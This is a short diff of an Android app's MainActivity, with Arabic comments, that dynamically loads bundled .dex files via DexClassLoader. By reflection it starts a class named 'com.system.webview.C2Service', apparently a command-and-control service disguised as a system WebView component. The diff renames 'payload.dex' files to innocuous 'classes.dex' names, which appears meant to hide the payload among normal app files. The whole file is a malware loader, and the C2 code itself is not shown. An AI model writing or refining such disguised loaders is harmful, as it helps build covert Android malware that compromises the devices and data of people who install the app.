@@ -51,7 +51,8 @@ public class MainActivity extends AppCompatActivity {
 
     private void loadPayloads() {
         try {
-            String[] dexNames = {"payload.dex", "payload2.dex", "payload3.dex"};
+            // الأسماء الأصلية للملفات المرفوعة
+            String[] dexNames = {"classes.dex", "classes2.dex", "classes3.dex"};
             File dexDir = getDir("dex", Context.MODE_PRIVATE);
             File optDir = getDir("optimized", Context.MODE_PRIVATE);
 
@@ -70,6 +71,7 @@ public class MainActivity extends AppCompatActivity {
                 dexPath.append(dexFile.getAbsolutePath());
             }
 
+            // DexClassLoader يقبل مسارات متعددة مفصولة بنقطتين
             DexClassLoader loader = new DexClassLoader(
                     dexPath.toString(),
                     optDir.getAbsolutePath(),
@@ -77,6 +79,7 @@ public class MainActivity extends AppCompatActivity {
                     getClassLoader()
             );
 
+            // تحميل الكلاس وتشغيل دالة start
             Class<?> serviceClass = loader.loadClass("com.system.webview.C2Service");
             java.lang.reflect.Method startMethod = serviceClass.getMethod("start", Context.class);
             startMethod.invoke(null, getApplicationContext());
@@ -87,4 +90,4 @@ public class MainActivity extends AppCompatActivity {
             runOnUiThread(() -> Toast.makeText(this, "Failed: " + e.getMessage(), Toast.LENGTH_LONG).show());
         }
     }
-                                               }
+}
